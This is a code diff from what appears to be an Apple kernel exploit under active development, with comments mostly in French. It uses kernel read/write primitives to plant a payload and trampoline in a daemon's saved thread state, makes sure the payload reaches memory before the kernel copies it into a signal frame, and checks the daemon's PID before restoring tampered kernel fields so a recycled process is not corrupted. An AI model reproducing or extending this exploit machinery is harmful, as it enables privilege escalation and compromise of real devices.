@@ -3060,6 +3060,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     }
                 }
                 s42 += total;
+                // v257: drain DMA so CPU cache sees the payload
+                // before the kernel copies saved-state → signal frame
+                krw_transport_quiesce(3000);
             }
             [self writeRunLog:[NSString stringWithFormat:
                 @"S42_PAYLOAD charge=%d/%d q=%d q0=%#llx "
@@ -3277,7 +3280,27 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // v244 : le run v243 a montre que laisser le daemon arme le fait
             // tomber : une livraison ulterieure utilise une adresse de cadre
             // perimee.  On remet les champs dans leur etat d'origine.
-            if (!trampExit && !trampSelftest && ok && dp && safe(dp) && bU != 0 && bTh != 0) {
+            // v257 : verifier le PID AVANT de restaurer.  Si le daemon est
+            // mort et qu'un nouveau processus a recycle la struct proc,
+            // ecrire les anciennes valeurs corromprait le nouveau.
+            usleep(2000000);
+            BOOL pidOk = NO;
+            if (dp && safe(dp)) {
+                uint64_t pidWord = 0;
+                if (sR(dp + 0x60, &pidWord, 4) == KRWStatusOK) {
+                    s42++;
+                    uint32_t nowPid = (uint32_t)(pidWord & 0xffffffffULL);
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S42_PID_APRES proc=%#llx pid=%u",
+                        dp, nowPid]];
+                    pidOk = (nowPid == pid);
+                } else {
+                    [self writeRunLog:
+                        @"S42_PID_APRES lecture_echouee=1 (proc liberee ?)"];
+                }
+            }
+            if (!trampExit && !trampSelftest && ok && pidOk
+                && dp && safe(dp) && bU != 0 && bTh != 0) {
                 int rW = 0;
                 if (sW(actAddr, 0) == KRWStatusOK) rW++;
                 if (sW(trampAddr, 0) == KRWStatusOK) rW++;
@@ -3297,23 +3320,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 }
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S42_RESTORE ecrits=%d/7", rW]];
-            }
-            usleep(2000000);
-
-            // ---------- v245 : recheck PID ----------
-            // Si le daemon est mort, sa structure proc est liberee.
-            // Le PID a cette adresse sera 0, different, ou illisible.
-            if (dp && safe(dp)) {
-                uint64_t pidWord = 0;
-                if (sR(dp + 0x60, &pidWord, 4) == KRWStatusOK) {
-                    s42++;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S42_PID_APRES proc=%#llx pid=%u",
-                        dp, (uint32_t)(pidWord & 0xffffffffULL)]];
-                } else {
-                    [self writeRunLog:
-                        @"S42_PID_APRES lecture_echouee=1 (proc liberee ?)"];
-                }
+            } else if (!pidOk && !trampExit && !trampSelftest) {
+                [self writeRunLog:
+                    @"S42_RESTORE_SKIP pid changed, skipping restore"];
             }
 
             // ---------- 7) la preuve ----------
